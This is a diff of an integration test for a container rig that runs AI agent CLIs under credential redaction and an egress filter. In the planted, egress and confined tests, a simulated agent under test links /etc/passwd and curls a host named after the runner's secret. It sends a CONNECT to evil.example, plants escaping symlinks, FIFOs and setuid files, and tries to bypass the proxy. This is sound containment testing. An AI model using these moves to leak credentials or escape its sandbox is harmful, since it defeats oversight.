@@ -3,9 +3,10 @@
 shim — as the CLI's caller would see it: stdin, signals, argv[0], env —
 mcp-proxy, an MCP server's exit, its death with the proxy's, budgets under
 concurrency, revoke, --no-tools, timeout, interrupted turns, redaction,
-credential alternatives, the egress filter, work-dir seeds and copy-out,
-variant builds in real containers, and checks every trace record against its
-schema. Needs docker and the base image; a few minutes.
+credential alternatives, the egress filter, work-dir seeds and copy-out —
+what an AUT plants for the host dropped — variant builds in real
+containers, and checks every trace record against its schema. Needs docker
+and the base image; a few minutes.
 
 Usage: run.py [--keep DIR]   (keeps the session dirs, e.g. for a look)
 """
@@ -15,6 +16,7 @@ import json
 import os
 import shutil
 import signal
+import stat
 import subprocess
 import sys
 import tempfile
@@ -27,15 +29,14 @@ from pathlib import Path
 T = Path(__file__).resolve().parent
 RIG = T.parent / "skills" / "agent-vivisection" / "rig"
 LIB = RIG / "lib"
-if sys.version_info < (3, 11):
-    sys.exit(f"{Path(__file__).name}: needs Python 3.11+, "
-             f"not {sys.version.split()[0]}")
+SCRIPTS = RIG.parent / "scripts"
 sys.path.insert(0, str(LIB))  # the modules below
+import floor  # noqa: F401
 import tracelog
 from session import Session, SessionDir, TurnDir, read_json
 
 SECRET = "rig-test-secret-0451"  # the runner's credential
-EXTRA = "extra-credential-0451"  # forwarded with --env
+EXTRA = "extra-credential-0451"  # forwarded with --env-secret
 fails = []
 last_stderr = ""  # the last rig call's, for failure reports
 
@@ -106,7 +107,7 @@ def main(tmp):
     tool = f"tool={T / 'tool'}"
     r = rig("start", s.path, *base, "--tool", tool,
             "--mcp", f"echo={T / 'mcp-server.py'}",
-            "--env", "RIG_TEST_EXTRA", "--system-prompt", sp,
+            "--env-secret", "RIG_TEST_EXTRA", "--system-prompt", sp,
             "--label", "arm=a", "--label", "rep=1")
     check(r.returncode == 0, "start")
     if r.returncode:
@@ -132,6 +133,13 @@ def main(tmp):
             print(mcp("echo", "echo", text=x))
         print(os.environ["RIG_TEST_SECRET"], os.environ["RIG_TEST_EXTRA"])
         open("out.txt", "w").write("artifact")
+        secret = os.environ["RIG_TEST_SECRET"]
+        os.mkdir(f"{secret}-dir")
+        open(f"{secret}-dir/{secret}.txt", "w").write("named")
+        open(f"{secret}.txt", "w").write("mine")
+        open("[redacted].txt", "w").write("taken")
+        os.symlink("/etc/passwd", f"{secret}-link")
+        sh(f"curl -s https://{secret}.example/")
     """, "--max-invocations", "3", "--", "--extra-arg")
     contract = json.loads(t.final.splitlines()[0])
     check(t.rc == 0, "turn 1: exit 0")
@@ -160,7 +168,18 @@ def main(tmp):
           "turn.json counts")
     check(SECRET not in t.final and "[redacted] [redacted]" in t.final
           and "final.txt" in t.stats["redacted"],
-          "runner credential redacted; --env forwarded")
+          "runner credential redacted; --env-secret forwarded")
+    work = t.dir.work
+    check(not any(SECRET in str(x) for x in t.dir.path.rglob("*"))
+          and SECRET not in t.dir.stats.read_text()
+          and (work / "[redacted]-dir/[redacted].txt").read_text() == "named"
+          and (work / "[redacted].txt").read_text() == "taken"
+          and (work / "[redacted].txt-1").read_text() == "mine"
+          and {"work/[redacted]-dir", "work/[redacted]-dir/[redacted].txt",
+               "work/[redacted].txt-1"} <= set(t.stats["redacted"])
+          and t.stats["dropped"].get("work/[redacted]-link") == "link"
+          and t.stats["egress_denied"] == {"[redacted].example:443": 1},
+          "credential redacted from names: files, dropped, denied hosts")
     check(t.stats["probe_aware"] > 0,
           "probe_aware: rig paths in the transcript")
     check((t.dir.work / "out.txt").read_text() == "artifact"
@@ -221,11 +240,14 @@ def main(tmp):
     variants(tmp, base, turn)
     shim_fidelity(tmp, base, turn)
     tampered(tmp, base, turn)
+    planted(tmp, base, turn)
     interrupts(tmp, base, turn)
     mcp_exit(tmp, base, turn)
     work_files(tmp, base, turn)
     egress(tmp, base, turn)
     alternatives(tmp, base, turn)
+    reach(tmp, base, turn)
+    confined(tmp, base, turn)
     exec_cmd()
     proxy_death()
     refusals(tmp, base, s2)
@@ -233,8 +255,9 @@ def main(tmp):
 
 
 def image_tools(tmp, base, turn):
-    """--tool NAME: the image's own command, traced in place; --env
-    NAME=VALUE: a plain setting, not redacted."""
+    """--tool NAME: the image's own command, traced in place; --env: a
+    plain setting, not redacted; a runner whose CLI the image lacks
+    refused."""
     s = SessionDir(tmp / "s3")
     r = rig("start", s.path, *base, "--tool", "base64", "--tool", "stat",
             "--env", "RIG_TEST_PLAIN=plain-0451")
@@ -245,8 +268,8 @@ def image_tools(tmp, base, turn):
     real = session.tools["base64"].image_path
     check(real and real.startswith("/usr/") and session.tools["base64"].kind
           == "tool" and session.tools["base64"].sha256 is None
-          and session.settings == {"RIG_TEST_PLAIN": "plain-0451"},
-          "session.json: image tool's path, no digest; settings")
+          and session.env == {"RIG_TEST_PLAIN": "plain-0451"},
+          "session.json: image tool's path, no digest; --env's")
     t = turn(s, r"""
         print(sh("printf hi | base64"))
         print(sh("command -v base64"))
@@ -281,6 +304,23 @@ def image_tools(tmp, base, turn):
           and "kill (builtin kill)" in r.stderr,
           "start refuses: tools the AUT's shell has builtins of")
     rig("stop", tmp / "neg-builtin")
+    unbuilt = tmp / "unbuilt" / "adapter.py"
+    unbuilt.parent.mkdir()
+    unbuilt.write_text(textwrap.dedent("""\
+        import runner
+        RUNNER = runner.Runner(
+            credentials=[], hosts=[], version="unbuilt",
+            install=runner.Install(upstream="https://example.invalid/",
+                                   script="true"),
+            turn=lambda turn: 0, commands=None)
+        if __name__ == "__main__":
+            runner.main(RUNNER)
+    """))
+    r = rig("start", tmp / "neg-unbuilt", "--runner", unbuilt, "--model", "m")
+    check(r.returncode != 0 and "Install is not in the image" in r.stderr
+          and "run: rig build" in r.stderr,
+          "start refuses: a runner whose Install the image lacks")
+    rig("stop", tmp / "neg-unbuilt")
 
 
 def variants(tmp, base, turn):
@@ -319,7 +359,8 @@ def shim_fidelity(tmp, base, turn):
     """The CLI runs as its caller would run it: stdin read only as far as
     the CLI reads — a `while read` loop around it, a slow producer, a
     partial reader; SIGPIPE; signals forwarded, a death by one re-raised;
-    argv[0] its name, its env the caller's; odd argv bytes; a closed
+    argv[0] its name, its env the caller's (credentials: reach()); odd
+    argv bytes; a closed
     stdout; a directory as stdin; a call running past the turn."""
     s = SessionDir(tmp / "s9")
     tools = [x for t in ("stat", "head", "yes", "sleep", "env")
@@ -341,8 +382,9 @@ def shim_fidelity(tmp, base, turn):
                        "'sleep 30'; do sleep 0.05; done; kill $p; wait $p; "
                        "echo $?; ps -eo args | grep -cx 'sleep 30'"),
             ("argv0", "stat --bogus-0451 2>&1 | head -n 1"),
-            ("env", "diff <(env | grep -v ^_=) <(/usr/bin/env | grep -v ^_=)"
-                    " && echo same"),
+            ("env", "diff <(env | grep -v ^_=) <(/usr/bin/env | grep -v -e "
+                    "^_= -e ^RIG_TEST_SECRET=) && /usr/bin/env | grep -c "
+                    "^RIG_TEST_SECRET="),
             ("badarg", "stat $'\\xff' >/dev/null 2>&1; echo $?"),
             ("closed", "stat -c %n / >&-; echo $?"),
             ("dirin", "stat -L -c %F /dev/stdin < /; echo $?"),
@@ -371,8 +413,9 @@ def shim_fidelity(tmp, base, turn):
                   for x in by.get("sleep", [])),
           "signals: forwarded to the CLI, its death recorded and re-raised")
     check(out.get("argv0", "").startswith("stat: ")
-          and out.get("env") == "same\n",
-          "the CLI's argv[0] is its name; its env the caller's")
+          and out.get("env") == "1\n",
+          "the CLI's argv[0] is its name; its env the caller's, but the "
+          "runner's credential")
     check(out.get("badarg") == "1\n" and any(
               x["argv"] == ["stat", "\ufffd"] for x in by.get("stat", [])),
           "argv: invalid UTF-8 replaced in the record, the CLI run")
@@ -418,6 +461,82 @@ def tampered(tmp, base, turn):
           and not t.dir.trace.is_symlink() and not t.dir.raw_trace.exists(),
           "tampered raw trace: plants skipped, trace.jsonl not followed")
     rig("stop", s.path)
+
+
+def planted(tmp, base, turn):
+    """An AUT that plants for the host, in its out dir and work dir: links
+    out of the turn dir — absolute or not, at the rig's own paths, in the
+    work dir's place — a dir at a rig path, a FIFO under a transcript's
+    name, a setuid file: dropped or cleared, each recorded; nothing outside
+    the turn dir followed, the turn not hung; a link within it, an
+    executable kept."""
+    s = SessionDir(tmp / "s14")
+    r = rig("start", s.path, *base)
+    check(r.returncode == 0, "start: planted copy-out")
+    if r.returncode:
+        return
+    canary, away = tmp / "canary-planted", tmp / "away"
+    canary.write_text("canary")
+    t = turn(s, rf"""
+        raw = sh("sed -n 's/^trace_dir //p' /opt/rig/state/turn").strip()
+        out = os.path.dirname(raw)
+        os.symlink("{canary}", f"{{out}}/turn.json")
+        os.symlink("{canary}", f"{{out}}/prompt.txt")
+        os.symlink("{away}", f"{{out}}/work")
+        os.mkdir(f"{{out}}/egress.jsonl")
+        os.symlink("../../..", f"{{out}}/up")
+        os.symlink("final.txt", f"{{out}}/near")
+        os.mkfifo(f"{{out}}/transcript.x")
+        open(f"{{out}}/suid", "w").write("x")
+        os.chmod(f"{{out}}/suid", 0o4755)
+        os.symlink("{canary}", "leak")
+        os.mkfifo("pipe")
+        open("run.sh", "w").write("#!/bin/sh\n")
+        os.chmod("run.sh", 0o755)
+        print("planted")
+    """, "--timeout", "60")
+    within = t.dir.path.resolve()
+    out = [p for p in within.rglob("*") if p.is_symlink()
+           and not Path(os.path.realpath(p)).is_relative_to(within)]
+    suid = (t.dir.path / "suid").stat().st_mode
+    check(t.rc == 0 and t.final.strip() == "planted"
+          and t.stats["dropped"] == {
+              "turn.json": "link", "prompt.txt": "link", "work": "link",
+              "egress.jsonl": "rig_path", "up": "link",
+              "transcript.x": "special", "work/leak": "link",
+              "work/pipe": "special"}
+          and canary.read_text() == "canary" and not away.exists()
+          and not out and (t.dir.path / "near").is_symlink()
+          and all(f.is_file() and not f.is_symlink() for f in (
+              t.dir.prompt, t.dir.stats, t.dir.egress))
+          and not suid & stat.S_ISUID and suid & stat.S_IXUSR
+          and os.access(t.dir.work / "run.sh", os.X_OK),
+          "planted for the host: dropped, recorded, nothing followed")
+    prompt = tmp / "planted.py"
+    prompt.write_text(textwrap.dedent(r"""
+        import socket
+        raw = sh("sed -n 's/^trace_dir //p' /opt/rig/state/turn").strip()
+        os.mkdir(os.path.join(os.path.dirname(raw), "usage.json"))
+        open("\x1b[2Jx", "w").write("x")
+        c = socket.create_connection(("egress", 3128))
+        c.sendall(b"CONNECT \x1b[2Jevil.example:443 HTTP/1.1\r\n\r\n")
+        c.recv(4096)
+        c.close()
+        print("planted")
+    """))
+    r = rig("turn", s.path, "--prompt-file", prompt)
+    td = s.turn(2)
+    summary = subprocess.run([sys.executable, SCRIPTS / "summarize.py",
+                              "--sessions", s.path], capture_output=True)
+    check(td.usage.is_dir() and "no_usage" in td.faults()
+          and summary.returncode == 0,
+          "a dir at usage.json: fault no_usage; summarize reads on")
+    rig("stop", s.path)
+    diff = s.fs_diff.read_text()
+    check("\x1b" not in r.stdout + diff
+          and "\\x1b[2Jevil.example:443 x1" in r.stdout
+          and "/\\x1b[2Jx\n" in diff,
+          "characters not printable escaped: denied hosts, fs-diff.txt")
 
 
 def interrupts(tmp, base, turn):
@@ -535,17 +654,17 @@ def egress(tmp, base, turn):
     and other hosts refused, no route around it; each turn's requests
     logged; the sidecar and network gone at stop. --open-network: none."""
     s = SessionDir(tmp / "s5")
-    r = rig("start", s.path, *base, "--allow-host", "aut")
+    r = rig("start", s.path, *base, "--allow-host", "aut:8000")
     check(r.returncode == 0, "start: egress filter")
     if r.returncode:
         return
     egress = Session.load(s).egress
-    check(egress is not None and egress.allow == ["aut"],
+    check(egress is not None and egress.allow == ["aut:8000"],
           "session.json: allowed hosts")
     if egress is None:
         return
     t = turn(s, r"""
-        import time
+        import socket, time
         srv = subprocess.Popen(["/opt/rig/bin/python3", "-m", "http.server",
                                 "8000"], cwd="/tmp",
                                stdout=subprocess.DEVNULL,
@@ -558,8 +677,15 @@ def egress(tmp, base, turn):
                 break
             time.sleep(0.1)
         print("tunnel", code)
+        print("port", sh("curl -s -p -o /dev/null -w '%{http_code}' "
+                         "http://aut:8001/"))
         print("denied", sh("curl -s -o /dev/null -w '%{http_code} ' "
                            "https://example.com/; echo rc=$?").split())
+        try:
+            socket.getaddrinfo("example.com", 443)
+            print("dns resolved")
+        except OSError:
+            print("dns none")
         print("plain", sh("curl -s http://aut:8000/"))
         print("bypass", sh("curl -s --noproxy '*' -m 3 -o /dev/null "
                            "http://1.1.1.1/; echo $?").strip())
@@ -567,17 +693,18 @@ def egress(tmp, base, turn):
     """)
     lines = t.final.splitlines()
     bypass = next(x for x in lines if x.startswith("bypass")).split()[1]
-    check("tunnel 200" in lines
+    check("tunnel 200" in lines and "port 000" in lines
           and "denied ['000', 'rc=56']" in lines
           and any("only HTTPS (CONNECT)" in x for x in lines)
-          and bypass != "0", "tunnel to an allowed host; others refused; "
-                             "no route around the filter")
+          and bypass != "0" and "dns none" in lines,
+          "tunnel to an allowed host and port; others refused; no route "
+          "around the filter, no DNS")
     log = [json.loads(x) for x in t.dir.egress.read_text().splitlines()]
     check(log and {(x["host"], x["port"], x["allowed"]) for x in log}
-          == {("aut", 8000, True), ("example.com", 443, False),
-              ("aut", 8000, False)}
+          == {("aut", 8000, True), ("aut", 8001, False),
+              ("example.com", 443, False), ("aut", 8000, False)}
           and t.stats["egress_denied"] == {"example.com:443": 1,
-                                           "aut:8000": 1},
+                                           "aut:8001": 1, "aut:8000": 1},
           "egress.jsonl and turn.json egress_denied")
     t = turn(s, 'print(sh("curl -s https://example.org/"))')
     check(len(t.dir.egress.read_text().splitlines()) == 1
@@ -591,6 +718,33 @@ def egress(tmp, base, turn):
                           capture_output=True, text=True).stdout
     check(gone.returncode != 0 and not left.strip(),
           "stop: sidecar and network removed")
+
+    s = SessionDir(tmp / "s18")
+    r = rig("start", s.path, *base, "--allow-host", "*:8000")
+    check(r.returncode == 0, "start: egress filter, `*`")
+    if r.returncode:
+        return
+    t = turn(s, r"""
+        import time
+        srv = subprocess.Popen(["/opt/rig/bin/python3", "-m", "http.server",
+                                "8000"], cwd="/tmp",
+                               stdout=subprocess.DEVNULL,
+                               stderr=subprocess.DEVNULL)
+        for _ in range(50):  # the server's start, reached past the proxy
+            if sh("curl -s -o /dev/null -w '%{http_code}' "
+                  "http://localhost:8000/") == "200":
+                break
+            time.sleep(0.1)
+        print(sh("curl -s -p -o /dev/null -w '%{http_connect}' "
+                 "http://aut:8000/"))
+        srv.terminate()
+    """)
+    log = [json.loads(x) for x in t.dir.egress.read_text().splitlines()]
+    check(t.final.strip() == "403"
+          and [(x["host"], x["port"], x["allowed"]) for x in log]
+          == [("aut", 8000, False)],
+          "egress: `*` refuses a private address")
+    rig("stop", s.path)
 
     s = SessionDir(tmp / "s6")
     prompt = tmp / "open.py"
@@ -642,6 +796,68 @@ def alternatives(tmp, base, turn):
           and "RIG_TEST_SECRET" in r.stderr,
           "turn refuses: a credential too short to redact")
     rig("stop", s.path)
+
+
+def reach(tmp, base, turn):
+    """The runner's credentials reach the agent CLI, not its tools — CLIs,
+    MCP servers — unless --env-secret names them too; --env-secret's reach
+    all."""
+    names = ["RIG_TEST_EXTRA", "RIG_TEST_SECRET"]
+    also = ["--env-secret", "RIG_TEST_SECRET"]
+    for sname, extra, tools in (("s15", [], ["RIG_TEST_EXTRA"]),
+                                ("s16", also, names)):
+        s = SessionDir(tmp / sname)
+        r = rig("start", s.path, *base, "--tool", "env",
+                "--mcp", f"echo={T / 'mcp-server.py'}",
+                "--env-secret", "RIG_TEST_EXTRA", *extra)
+        check(r.returncode == 0, f"start: credential reach, {sname}")
+        if r.returncode:
+            continue
+        t = turn(s, f"""
+            names = {names!r}
+            cli = [x.partition("=")[0] for x in sh("env").splitlines()]
+            print(json.dumps({{
+                "own": [n for n in names if n in os.environ],
+                "cli": [n for n in names if n in cli],
+                "mcp": [n for n in names
+                        if n in mcp("echo", "env").splitlines()]}}))
+        """)
+        seen = json.loads(t.final)
+        check(t.rc == 0 and seen == {"own": names, "cli": tools,
+                                     "mcp": tools},
+              f"credentials reach tools: {', '.join(tools)}")
+        rig("stop", s.path)
+
+
+def confined(tmp, base, turn):
+    """The AUT's container, the egress sidecar, rig exec's: no
+    capabilities — root's neither — no privileges gained by setuid, a
+    process cap."""
+    s = SessionDir(tmp / "s17")
+    r = rig("start", s.path, *base)
+    check(r.returncode == 0, "start: confined")
+    if r.returncode:
+        return
+    session = Session.load(s)
+    assert session.egress
+    for what, name in (("the AUT's container", session.container),
+                       ("the egress sidecar", session.egress.proxy)):
+        host = json.loads(subprocess.run(
+            ["docker", "inspect", "--format", "{{json .HostConfig}}", name],
+            capture_output=True, text=True).stdout)
+        check(host["CapDrop"] == ["ALL"] and host["PidsLimit"] == 4096
+              and "no-new-privileges" in (host["SecurityOpt"] or []),
+              f"confined: {what}")
+    status = "grep -E '^(CapEff|NoNewPrivs):' /proc/self/status"
+    want = ["CapEff:", "0" * 16, "NoNewPrivs:", "1"]
+    t = turn(s, f"print(sh({status!r}))")
+    root = subprocess.run(["docker", "exec", "-u", "root", session.container,
+                           "sh", "-c", status], capture_output=True, text=True)
+    check(t.final.split() == want and root.stdout.split() == want,
+          "confined: the AUT's commands, root's in its container")
+    rig("stop", s.path)
+    r = rig("exec", "--", "sh", "-c", status)
+    check(r.stdout.split() == want, "confined: rig exec")
 
 
 def exec_cmd():
@@ -709,10 +925,16 @@ def refusals(tmp, base, existing):
              (["--mcp", "noequals"], "NAME=PATH"),
              (["--file", f"../x={tmp}"], "REL inside the work dir"),
              (["--file", f"x={tmp / 'no-such-0451'}"], "no such file"),
-             (["--tool", f"n={tmp / 'noshebang'}"], "nor a #! script")]
+             (["--tool", f"n={tmp / 'noshebang'}"], "nor a #! script"),
+             (["--env", "RIG_TEST_EXTRA"], "--env-secret RIG_TEST_EXTRA"),
+             (["--env-secret", "X=value-0451"], "its value set at each turn"),
+             (["--env-secret", "sk-value-0451"], "--env-secret wants NAME"),
+             (["--env", "sk-value-0451"], "--env wants NAME=VALUE"),
+             (["--allow-host", "aut:x"], "not HOST[:PORT]")]
     for args, msg in cases:
         r = rig("start", tmp / "neg", *base, *args)
         check(r.returncode != 0 and msg in r.stderr
+              and "value-0451" not in r.stderr
               and not (tmp / "neg").exists(), f"start refuses: {msg}")
     r = rig("start", existing.path, *base)
     check(r.returncode != 0 and "session exists" in r.stderr,
